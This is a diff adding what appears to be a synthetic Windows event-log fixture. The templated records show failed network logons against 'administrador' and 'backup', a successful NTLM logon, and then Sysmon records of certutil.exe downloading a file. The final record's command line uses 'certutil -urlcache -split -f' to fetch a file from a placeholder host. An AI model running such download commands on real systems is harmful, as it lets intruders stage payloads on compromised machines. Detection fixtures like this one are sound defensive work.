@@ -1,0 +1,8 @@
+[
+  {"@timestamp":"__DATE__.511Z","host":"fin-ws-07","channel":"Security","provider":"Microsoft-Windows-Security-Auditing","EventID":4625,"data":{"TargetUserName":"administrador","IpAddress":"__IP__","LogonType":3,"Status":"0xC000006D","SubStatus":"0xC0000064"}},
+  {"@timestamp":"__DATE__.733Z","host":"fin-ws-07","channel":"Security","provider":"Microsoft-Windows-Security-Auditing","EventID":4625,"data":{"TargetUserName":"administrador","IpAddress":"__IP__","LogonType":3,"Status":"0xC000006D","SubStatus":"0xC000006A"}},
+  {"@timestamp":"__DATE__.901Z","host":"fin-ws-07","channel":"Security","provider":"Microsoft-Windows-Security-Auditing","EventID":4625,"data":{"TargetUserName":"backup","IpAddress":"__IP__","LogonType":3,"Status":"0xC000006D","SubStatus":"0xC0000064"}},
+  {"@timestamp":"__DATE__.145Z","host":"fin-ws-07","channel":"Security","provider":"Microsoft-Windows-Security-Auditing","EventID":4624,"data":{"TargetUserName":"administrador","IpAddress":"__IP__","LogonType":3,"AuthenticationPackageName":"NTLM"}},
+  {"@timestamp":"__DATE__.402Z","host":"fin-ws-07","channel":"Microsoft-Windows-Sysmon/Operational","provider":"Microsoft-Windows-Sysmon","EventID":11,"data":{"Image":"C:\\Windows\\System32\\certutil.exe","TargetFilename":"C:\\Users\\administrador\\Downloads\\__FILE__"}},
+  {"@timestamp":"__DATE__.550Z","host":"fin-ws-07","channel":"Microsoft-Windows-Sysmon/Operational","provider":"Microsoft-Windows-Sysmon","EventID":1,"data":{"Image":"C:\\Windows\\System32\\certutil.exe","CommandLine":"certutil.exe -urlcache -split -f http://__IP__/__FILE__ __FILE__","User":"FIN-WS-07\\administrador","Hashes":"SHA256=275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f"}}
+]
